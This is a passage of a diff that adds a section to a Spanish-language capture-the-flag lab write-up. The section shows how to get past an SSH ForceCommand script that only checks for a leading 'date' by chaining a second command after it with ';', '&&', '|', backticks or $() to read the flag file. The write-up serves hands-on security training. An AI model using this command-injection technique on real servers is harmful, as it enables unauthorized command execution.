@@ -38,3 +38,28 @@ ssh -p 2331 -i alice_ecdsa alice@10.168.192.7 "cat ~/*flag* 2>/dev/null"
 
 > Si el `Connection refused` aparece antes de llegar al banner, es que el scenario de seclab no
 > está "running" todavía — hay que iniciarlo desde la página (no alcanza con tener el passcode).
+
+---
+
+## 2. The Force be with You
+
+📍 **Kali, en `~/Descargas`.** `eve` configuró su SSH del lado del server con `ForceCommand`
+apuntando a un script propio: cualquier comando que mandes por SSH se ignora y en su lugar corre
+ese script, que solo deja pasar si le pedís exactamente `date`. La idea es que el script valida
+el comando con algo tipo `[[ $SSH_ORIGINAL_COMMAND == date* ]]` y después lo ejecuta tal cual
+(sin sanitizar) — si el comando empieza con `date` pero tiene un separador de shell después
+(`;`, `&&`, `|`), el script lo deja pasar y el segundo comando también se ejecuta:
+
+```bash
+chmod 0600 eve_ecdsa
+ssh -p 2331 -i eve_ecdsa eve@10.168.192.7 "date; ls -la ~"
+```
+
+Con eso viendo el home, sacar el flag:
+
+```bash
+ssh -p 2331 -i eve_ecdsa eve@10.168.192.7 "date; cat ~/*flag* 2>/dev/null"
+```
+
+> Si `date; ...` no cuela, probar otros separadores de shell en el mismo lugar: `date && ...`,
+> `date | ...`, o con substitución de comando tipo `` date `cat ~/flag` ``/`date $(cat ~/flag)`.
